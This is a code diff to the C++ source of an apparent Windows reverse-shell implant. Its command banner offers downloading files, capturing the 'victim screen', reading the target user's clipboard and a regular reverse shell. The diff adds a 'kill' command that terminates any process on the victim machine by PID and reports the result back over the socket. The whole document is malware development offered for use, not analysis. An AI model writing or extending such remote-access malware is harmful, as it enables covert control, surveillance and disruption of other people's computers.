@@ -66,6 +66,7 @@ int main() {
     banner += reset + "download - Download a remote file. args: (string filename, string destPath)\r\n";
     banner += reset + "screenshot [path] - Capture victim screen as BMP\r\n";
     banner += reset + "getclipboard - get the current clipboard of target user.\r\n";
+    banner += reset + "kill - kill any process on the target machine using its PID. args: (int pid)\r\n";
     banner += reset + "show cmd - List this command pannel\r\n";
     banner += reset + "exit     - Terminate the connection\r\n";
     banner += yellow + "[!] also acts as a regular reverse shell\r\n";
@@ -292,6 +293,7 @@ int main() {
             avalCommands += reset + "download - Download a remote file. args: (string filename, string destPath)\r\n";
             avalCommands += reset + "screenshot [path] - Capture victim screen as BMP\r\n";
             avalCommands += reset + "getclipboard - get the current clipboard of target user.\r\n";
+            avalCommands += reset + "kill - kill any process on the target machine using its PID. args: (int pid)\r\n";
             avalCommands += reset + "show cmd - List this command pannel\r\n";
             avalCommands += reset + "exit     - Terminate the connection\r\n";
             avalCommands += yellow + "[!] also acts as a regular reverse shell\r\n";
@@ -410,6 +412,59 @@ int main() {
             CloseClipboard();
 
             send(sock, std::string(text).c_str(), std::string(text).length(), 0);
+            send(sock, prompt.c_str(), prompt.length(), 0);
+            continue;
+        }
+
+        if (cleanCommand.rfind("kill ", 0) == 0) {
+            string pidStr = cleanCommand.substr(5);
+            int intPid = 0;
+
+            try {
+                intPid = stoi(pidStr);
+            } catch (...) {
+                string eMsg = "[-] invalid PID\r\n";
+                send(sock, eMsg.c_str(), eMsg.length(), 0);
+                string prompt = returnPrompt();
+                send(sock, prompt.c_str(), prompt.length(), 0);
+                continue;
+            }
+
+            string prompt = returnPrompt();
+            HANDLE ps = OpenProcess(PROCESS_TERMINATE, FALSE, intPid);
+
+            if (ps == NULL) {
+                DWORD err = GetLastError();
+                string eMsg;
+                if (err == 5) {
+                    eMsg = "[-] ERROR_ACCESS_DENIED (not enough privileges / protected process)\r\n";
+                } else if (err == 87) {
+                    eMsg = "[-] ERROR_INVALID_PARAMETER (PID does not exist)\r\n";
+                } else {
+                    eMsg = "[-] OpenProcess failed, error code: " + to_string(err) + "\r\n";
+                }
+                send(sock, eMsg.c_str(), eMsg.length(), 0);
+                send(sock, prompt.c_str(), prompt.length(), 0);
+                continue;
+            }
+
+            if (TerminateProcess(ps, 1) == 0) {
+                DWORD err = GetLastError();
+                string eMsg;
+                if (err == 5) {
+                    eMsg = "[-] TerminateProcess: ERROR_ACCESS_DENIED\r\n";
+                } else {
+                    eMsg = "[-] TerminateProcess failed, error code: " + to_string(err) + "\r\n";
+                }
+                CloseHandle(ps);
+                send(sock, eMsg.c_str(), eMsg.length(), 0);
+                send(sock, prompt.c_str(), prompt.length(), 0);
+                continue;
+            }
+
+            CloseHandle(ps);
+            string okMsg = "[+] Process " + to_string(intPid) + " terminated\r\n";
+            send(sock, okMsg.c_str(), okMsg.length(), 0);
             send(sock, prompt.c_str(), prompt.length(), 0);
             continue;
         }
